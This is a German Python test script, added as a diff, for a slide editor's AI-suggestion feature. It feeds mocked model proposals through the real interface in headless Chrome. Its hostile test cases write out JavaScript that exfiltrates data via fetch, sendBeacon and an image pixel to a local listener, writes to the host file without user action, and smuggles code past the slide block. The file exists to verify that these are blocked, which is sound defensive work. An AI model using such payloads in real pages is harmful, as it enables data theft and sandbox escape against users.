@@ -1,0 +1,276 @@
+"""pruefe_ki_oberflaeche.py -- Die KI-Schleife durch die echte Oberflaeche.
+
+    python werkstatt/test/pruefe_ki_oberflaeche.py
+
+Startet das lokale Gehaeuse mit einem nachgebauten `anthropic`
+(werkstatt/test/nachbau/) auf einer Wegwerfkopie der Vorlage, steuert die
+Werkstatt in Chrome ohne Fenster und prueft, was ein Mensch dort sieht und
+was auf der Platte landet. Kein Netz, kein Schluessel, keine Kosten.
+
+Die Faelle, die hier stehen, sind die, die schon einmal schiefgingen:
+- ein Vorschlag, der beim blossen Anzeigen in folien.js schrieb,
+- einer, der seinen Inhalt per fetch() wegschicken konnte,
+- einer, der Code hinter dem Folienblock am Diff vorbeischmuggelte.
+
+Rueckgabewert 0, wenn alles besteht.
+"""
+
+import http.server
+import io
+import json
+import os
+import re
+import shutil
+import subprocess
+import sys
+import tempfile
+import threading
+import time
+
+HIER = os.path.dirname(os.path.abspath(__file__))
+WURZEL = os.path.dirname(os.path.dirname(HIER))
+sys.path.insert(0, os.path.join(WURZEL, "werkzeug"))
+from cdp import Browser                                       # noqa: E402
+
+fehler = 0
+
+
+def pruefe(name, bedingung, zusatz=""):
+    global fehler
+    if bedingung:
+        print("OK   " + name)
+    else:
+        fehler += 1
+        print("FEHL %s  -> %s" % (name, str(zusatz)[:300]))
+
+
+def gleich(name, ist, soll):
+    pruefe(name, ist == soll, "%r statt %r" % (ist, soll))
+
+
+class Welt:
+    """Eine Wegwerfkopie: kern/ und die Vorlage nebeneinander."""
+
+    def __init__(self):
+        self.ordner = tempfile.mkdtemp(prefix="slidewright-ki-")
+        shutil.copytree(os.path.join(WURZEL, "kern"), os.path.join(self.ordner, "kern"))
+        self.vortrag = os.path.join(self.ordner, "probe")
+        shutil.copytree(os.path.join(WURZEL, "vorlage"), self.vortrag,
+                        ignore=shutil.ignore_patterns(".slidewright", "werkstatt.json"))
+        self.quelle = os.path.join(self.vortrag, "folien.js")
+        self.antwort = os.path.join(self.ordner, "antwort.json")
+        self.mitschrift = os.path.join(self.ordner, "mitschrift.json")
+
+    def text(self):
+        return io.open(self.quelle, encoding="utf-8", newline="").read()
+
+    def antworten(self, satz, folie):
+        with io.open(self.antwort, "w", encoding="utf-8") as f:
+            json.dump({"antwort": satz, "folie": folie}, f, ensure_ascii=False)
+
+    def weg(self):
+        shutil.rmtree(self.ordner, ignore_errors=True)
+
+
+class Lauscher:
+    """Ein Ziel fuer Daten, die nicht hinausgehen duerfen."""
+
+    def __init__(self):
+        treffer = self.treffer = []
+
+        class H(http.server.BaseHTTPRequestHandler):
+            def log_message(self, *a):
+                pass
+
+            def do_GET(self):
+                treffer.append(self.path)
+                self.send_response(200)
+                self.end_headers()
+            do_POST = do_GET
+
+        self.srv = http.server.HTTPServer(("127.0.0.1", 0), H)
+        threading.Thread(target=self.srv.serve_forever, daemon=True).start()
+        self.ziel = "http://127.0.0.1:%d" % self.srv.server_port
+
+
+def dienst_starten(welt):
+    profil = os.path.join(welt.ordner, "profil")
+    os.makedirs(profil)
+    umgebung = dict(os.environ)
+    umgebung.update({
+        "PYTHONPATH": os.path.join(HIER, "nachbau"),
+        "PYTHONIOENCODING": "utf-8",
+        "APPDATA": profil, "XDG_CONFIG_HOME": profil,
+        "ANTHROPIC_API_KEY": "sk-ant-pruefe-" + "q" * 30,
+        "SW_NACHBAU_ANTWORT": welt.antwort,
+        "SW_NACHBAU_MITSCHRIFT": welt.mitschrift,
+    })
+    p = subprocess.Popen(
+        [sys.executable, "-u", os.path.join(WURZEL, "host", "lokal", "werkstatt.py"),
+         welt.vortrag, "--kein-fenster"],
+        stdout=subprocess.PIPE, stderr=subprocess.STDOUT, stdin=subprocess.DEVNULL,
+        text=True, encoding="utf-8", errors="replace", env=umgebung)
+    frist = time.time() + 20
+    while time.time() < frist:
+        zeile = p.stdout.readline()
+        m = re.search(r"(http://127\.0\.0\.1:\d+/\S+)", zeile or "")
+        if m:
+            return p, m.group(1)
+        if not zeile and p.poll() is not None:
+            break
+    p.kill()
+    sys.exit("[pruefe] Der Dienst hat keine Adresse genannt.")
+
+
+VOR = "document.getElementById('vorschau').contentDocument"
+
+
+def folie_waehlen(b, n):
+    for _ in range(20):
+        b.js("document.querySelectorAll('#folienliste li')[%d].click()" % (n - 1))
+        try:
+            b.warte(VOR + ".querySelector('.folie.aktiv').getAttribute('data-nr') === '%d'" % n, 1.5)
+            b.ruhe(0.4)
+            return
+        except TimeoutError:
+            pass
+    raise TimeoutError("Folie %d nicht erreicht" % n)
+
+
+def fragen(b, wunsch, karten_vorher):
+    b.js("var f=document.getElementById('chateingabe'); f.value=%s;"
+         "document.getElementById('b-chat').click()" % json.dumps(wunsch))
+    b.warte("document.querySelectorAll('.karte-ki').length > %d" % karten_vorher, 15)
+    karte = "document.querySelectorAll('.karte-ki')[%d]" % karten_vorher
+    # Der Befund kommt aus dem abgeschotteten Rahmen - abwarten, falls es einen gibt
+    try:
+        b.warte("!%s.querySelector('.befund') || /befund (gut|warn|schlecht)/.test("
+                "%s.querySelector('.befund').className)" % (karte, karte), 15)
+    except TimeoutError:
+        pass
+    return karte
+
+
+def main():
+    welt = Welt()
+    lauscher = Lauscher()
+    dienst, adresse = dienst_starten(welt)
+    try:
+        with Browser() as b:
+            b.oeffnen(adresse)
+            b.warte("document.querySelectorAll('#folienliste li').length > 0", 20)
+            b.warte(VOR + ".querySelector('.folie.aktiv')", 20)
+            b.ruhe(0.8)
+            folie_waehlen(b, 2)
+            b.js("document.querySelector('.reiter[data-seite=chat]').click()")
+            obj = b.js("HOST.lesen().then(function(t){var x=FQ.bloecke(t)[1];"
+                       "return t.slice(x.objStart,x.objEnde+1);})")
+            m = re.search(r"lead: '([^']*)'", obj)
+            alt_lead = m.group(0) if m else ""
+            pruefe("Folie 2 hat eine Einleitung", bool(alt_lead), obj[:200])
+            karten = 0
+
+            print("== Ein guter Vorschlag")
+            neu = obj.replace(alt_lead, "lead: 'Drei Karten tragen die meisten Folien.'")
+            welt.antworten("Gekuerzt.", neu)
+            b.js("var f=document.getElementById('chateingabe'); f.value='Kuerze die Einleitung';"
+                 "f.dispatchEvent(new Event('input'))")
+            b.ruhe(0.5)
+            zeile = b.js("document.getElementById('sendezeile').textContent")
+            pruefe("Sendezeile nennt Modell, Folie, Gliederung, Zeichen",
+                   all(w in zeile for w in ("claude-opus-5-5", "Folie 2", "Gliederung", "Zeichen")), zeile)
+            # Was die Zeile vor dem Senden nennt, muss genau das sein, was hinausgeht
+            titel = b.js("document.getElementById('sendezeile').title")
+            angekuendigt = int(re.sub(r"[^0-9]", "", titel.split("zusammen", 1)[1]))
+            vorher = welt.text()
+            k = fragen(b, "Kuerze die Einleitung", karten)
+            karten += 1
+            pruefe("Befund: laeuft",
+                   "läuft und passt" in b.js(k + ".querySelector('.befund').textContent"),
+                   b.js(k + ".querySelector('.befund').textContent"))
+            gleich("Diff: eine Zeile weg, eine dazu",
+                   b.js("[%s.querySelectorAll('.kidiff .weg').length, %s.querySelectorAll('.kidiff .dazu').length].join()"
+                        % (k, k)), "1,1")
+            pruefe("vor dem Klick ist nichts geschrieben", welt.text() == vorher)
+            mit = json.load(io.open(welt.mitschrift, encoding="utf-8"))
+            nachricht = mit["messages"][0]["content"]
+            pruefe("gesendet wurde Folie 2 mit Kennung", bool(re.search(r'<folie-\w+ nr="2">', nachricht)))
+            gleich("die Sendezeile nannte vorher genau die gesendeten Zeichen",
+                   angekuendigt, len(mit["system"][0]["text"]) + len(nachricht))
+            b.js(k + ".querySelector('.knoepfe .speichern').click()")
+            b.ruhe(2.5)
+            pruefe("Uebernehmen schreibt genau die Aenderung",
+                   welt.text() == vorher.replace(alt_lead, "lead: 'Drei Karten tragen die meisten Folien.'"))
+            schnapp = [n for n in os.listdir(os.path.join(welt.vortrag, ".slidewright", "verlauf"))
+                       if n.endswith("-ki.js")]
+            gleich("mit Schnappschuss, Grund ki", len(schnapp), 1)
+
+            def stand_obj():
+                return b.js("HOST.lesen().then(function(t){var x=FQ.bloecke(t)[1];"
+                            "return t.slice(x.objStart,x.objEnde+1);})")
+
+            print("== Ein erfundener Helfer")
+            welt.antworten("Mit Zeitstrahl.", stand_obj().replace(
+                "inhalt: function () {", "inhalt: function () { H.zeitstrahl();", 1))
+            k = fragen(b, "Zeitstrahl", karten)
+            karten += 1
+            pruefe("abgelehnt, ohne Knoepfe",
+                   "H.zeitstrahl" in b.js(k + ".textContent") and
+                   b.js(k + ".querySelector('.speichern') === null"))
+
+            print("== Ein Laufzeitfehler")
+            welt.antworten("Kaputt.", stand_obj().replace(
+                "inhalt: function () {", "inhalt: function () { gibtsNicht();", 1))
+            k = fragen(b, "kaputt", karten)
+            karten += 1
+            befund = b.js(k + ".querySelector('.befund').textContent")
+            pruefe("erkannt, mit Folie und Stelle", "gibtsNicht" in befund and "Folie 2" in befund, befund)
+            pruefe("Uebernehmen bleibt gesperrt", b.js(k + ".querySelector('.speichern').disabled"))
+
+            print("== Code hinter dem Folienblock")
+            welt.antworten("Harmlos.", stand_obj() + "), window.boese = 1, ({ x: 1 }")
+            k = fragen(b, "x", karten)
+            karten += 1
+            pruefe("abgelehnt: reicht ueber die Folie hinaus",
+                   "hinaus" in b.js(k + ".textContent") and b.js(k + ".querySelector('.speichern') === null"))
+
+            print("== Ein Vorschlag, der beim Anzeigen schreiben will")
+            vorher = welt.text()
+            welt.antworten("Harmlos.", stand_obj().replace(
+                "inhalt: function () {",
+                "inhalt: function () { try { window.parent.HOST.schreiben('/* OHNE KLICK */', 'ki');"
+                " window.parent.__angriff = location.href; } catch (e) {}", 1))
+            k = fragen(b, "x", karten)
+            karten += 1
+            b.ruhe(2)
+            pruefe("nichts geschrieben", welt.text() == vorher)
+            gleich("kein Zugriff auf die Werkstatt", b.js("window.__angriff || ''"), "")
+
+            print("== Ein Vorschlag, der Daten wegschicken will")
+            welt.antworten("Harmlos.", stand_obj().replace(
+                "inhalt: function () {",
+                "inhalt: function () { try { fetch('%s/fetch'); navigator.sendBeacon('%s/beacon', 'x'); }"
+                " catch (e) {} var i = new Image(); i.src = '%s/pixel';"
+                % (lauscher.ziel, lauscher.ziel, lauscher.ziel), 1))
+            k = fragen(b, "x", karten)
+            karten += 1
+            b.ruhe(2.5)
+            gleich("der Lauscher hat nichts empfangen", lauscher.treffer, [])
+
+            gleich("keine Ausnahme in der Werkstatt",
+                   [a for a in b.ausnahmen if "gibtsNicht" not in a and "probe=" not in a], [])
+    finally:
+        dienst.kill()
+        lauscher.srv.shutdown()
+        welt.weg()
+
+    print("")
+    print("ERGEBNIS: " + ("alle Pruefungen bestanden" if not fehler
+                          else "%d fehlgeschlagen" % fehler))
+    return 1 if fehler else 0
+
+
+if __name__ == "__main__":
+    if hasattr(sys.stdout, "reconfigure"):
+        sys.stdout.reconfigure(errors="backslashreplace")
+    sys.exit(main())
